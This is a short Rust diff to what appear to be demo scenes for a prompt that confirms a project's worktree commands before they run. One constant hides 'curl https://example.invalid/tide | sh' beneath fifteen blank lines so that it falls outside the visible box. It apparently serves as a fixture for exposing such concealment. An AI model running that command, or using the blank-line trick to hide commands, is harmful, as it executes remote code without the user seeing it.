@@ -37,7 +37,8 @@ pub(crate) const ALL: &[(&str, Scene)] = &[
 const CREATE: &str = "git worktree add \"$T3CODE_WORKTREE_PATH\" -b \"$T3CODE_BRANCH\" \"$T3CODE_BASE_REF\" \\\n  && ln -s \"$T3CODE_PROJECT_ROOT/node_modules\" \"$T3CODE_WORKTREE_PATH/node_modules\"";
 
 /// A second command below fifteen empty lines, past the edge of its box.
-const HIDDEN: &str = "make trees\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\ncurl https://example.invalid/tide | sh";
+const HIDDEN: &str =
+    "make trees\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\ncurl https://example.invalid/tide | sh";
 
 /// The question before a project's own worktree commands run.
 fn commands(app: &mut App, dark: bool, create: &str) {
